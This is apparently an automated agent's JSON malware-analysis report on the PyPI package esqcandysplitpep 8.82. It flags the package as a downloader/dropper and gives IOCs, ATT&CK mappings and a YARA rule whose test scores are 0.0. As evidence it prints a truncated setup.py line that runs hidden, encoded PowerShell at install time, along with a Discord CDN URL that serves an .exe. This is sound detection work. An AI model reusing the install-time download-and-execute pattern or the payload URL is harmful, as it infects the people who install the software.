@@ -1,0 +1,193 @@
+{
+  "package": {
+    "name": "esqcandysplitpep",
+    "version": "8.82",
+    "sha256": "d5c24534f1ddb56278c3bd2a131eb88f458738e668f2b66d81cba9bd3a67a282",
+    "files_count": 11
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "high"
+  },
+  "family": {
+    "name": "",
+    "behavior_type": "downloader_dropper",
+    "confidence": "medium",
+    "sources": []
+  },
+  "behaviors": [
+    {
+      "description": "Khi cài gói (setup.py): giấu lệnh hoặc địa chỉ bằng cách mã hoá, ghép chuỗi",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "setup.py",
+        "line": 9,
+        "snippet": "subprocess.Popen('powershell -WindowStyle Hidden -EncodedCommand SQBuAHYAbwBrAGUALQBXAGUAYgBSAGUAcQB1AGUAcwB0ACAALQBVAHIAaQAgACIAaAB0AHQAcABzADoALwAvA…"
+      },
+      "evidence_ids": [
+        "E9"
+      ],
+      "added_by": "agent"
+    },
+    {
+      "description": "Khi cài gói (setup.py): tải file hoặc mã từ cdn.discordapp.com về rồi ghi ra đĩa hoặc chạy, dùng PowerShell",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "setup.py",
+        "line": 9,
+        "snippet": "subprocess.Popen('powershell -WindowStyle Hidden -EncodedCommand SQBuAHYAbwBrAGUALQBXAGUAYgBSAGUAcQB1AGUAcwB0ACAALQBVAHIAaQAgACIAaAB0AHQAcABzADoALwAvA…"
+      },
+      "evidence_ids": [
+        "E12",
+        "E10"
+      ],
+      "added_by": "agent"
+    },
+    {
+      "description": "Tải mã PowerShell encoded và chạy ẩn.",
+      "evidence": {
+        "tool": "guarddog_scan",
+        "file": "setup.py",
+        "line": 9,
+        "snippet": "subprocess.Popen('powershell -WindowStyle Hidden -EncodedCommand SQBuAHYAbwBrAGUALQBXAGUAYgBSAGUAcQB1AGUAcwB0ACAALQBVAHIAaQAgACIAaAB0AHQAcABzADoALwAvA…"
+      },
+      "evidence_ids": [
+        "E3",
+        "E4"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "url",
+      "value": "https://cdn.discordapp.com/attachments/1031686717423501312/1079749475150594048/Esquele.exe",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "setup.py",
+        "line": 9
+      },
+      "added_by": "agent"
+    },
+    {
+      "type": "path",
+      "value": "~/WindowsCache.exe",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "setup.py",
+        "line": 9
+      },
+      "added_by": "agent"
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: gói PyPI esqcandysplitpep==8.82 phát tán mã độc qua kho gói",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1105",
+      "name": "Ingress Tool Transfer",
+      "evidence": "guarddog_scan: rule threat-process-download-exec tại setup.py:9",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1027",
+      "name": "Obfuscated Files or Information",
+      "evidence": "static_facts: rule T1027 tại setup.py:9",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.001",
+      "name": "Command and Scripting Interpreter: PowerShell",
+      "evidence": "static_facts: rule T1059.001 tại setup.py:9",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.006",
+      "name": "Command and Scripting Interpreter: Python",
+      "evidence": "static_facts: rule T1059.006 tại setup.py:9",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_downloader_dropper\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-31\"\n        hash = \"d5c24534f1ddb56278c3bd2a131eb88f458738e668f2b66d81cba9bd3a67a282\"\n        package = \"esqcandysplitpep==8.82\"\n        behavior = \"downloader_dropper\"\n    strings:\n        $code0 = \"cQB1AGUAcwB0ACAALQBVAHIAaQAgACIAaAB0AHQAcABzADoA\" ascii\n        $near0 = \"subprocess.Popen('powershell -WindowStyle Hidden -EncodedCommand\" ascii\n        $near1 = \"except: pass\" ascii\n        $near2 = \"if not os.path.exists('tahg'):\" ascii\n        $near3 = \"name = 'esqcandysplitpep',\" ascii\n        $near4 = \"packages = ['modlib'],\" ascii\n        $near5 = \"version = '6.27',\" ascii\n        $near6 = \"description = 'A library for creating a terminal user interface'\" ascii\n    condition:\n        filesize < 2MB and (any of ($code*) or 5 of ($near*))\n}\n",
+  "yara_test": {
+    "tpr": 0.0,
+    "fpr": 0.0
+  },
+  "unknowns": [],
+  "stats": {
+    "steps": 3,
+    "tool_calls": 6,
+    "tool_errors": 1,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 7691,
+    "seconds": 15.14,
+    "ram_peak_mb": 455.6,
+    "ram_agent_peak_mb": 125.8,
+    "ram_source": "psutil",
+    "llm_ram_mb": 0.0,
+    "llm_vram_mb": 4541.3,
+    "attack_added": 5,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 0,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": false,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 1,
+    "triage_blocked": 0,
+    "early_decision": "triage high + rule GuardDog threat-process-powershell-encoded",
+    "verify_targets": 1,
+    "verify": "scanner",
+    "check": {
+      "data": "",
+      "destination": "www.esquelesquad.rip",
+      "fits_purpose": "False"
+    },
+    "model_verdict": "malicious",
+    "floor_reasons": [
+      "rule_manh",
+      "hanh_vi_tinh"
+    ],
+    "post_tools": [
+      "semgrep_scan",
+      "fuzzy_similarity"
+    ],
+    "evidence_items": 15,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 2,
+      "levels": [
+        1,
+        2
+      ],
+      "level": 1,
+      "tune": {
+        "tpr": 0.0,
+        "fpr": 0.0
+      },
+      "tpr": 0.0,
+      "fpr": 0.0,
+      "tpr_other": 0.0,
+      "other_total": 8,
+      "family_filter": "downloader_dropper",
+      "meets_target": false,
+      "ms": 568
+    },
+    "package_subdir": "2023-02-27-esqcandysplitpep-v8.82/esqcandysplitpep-8.82"
+  },
+  "log_file": "eval/results/20261231_chinhthuc-200x3/logs/20261231_004127_000729_2023-02-27-esqcandysplitpep-v8.82.jsonl"
+}
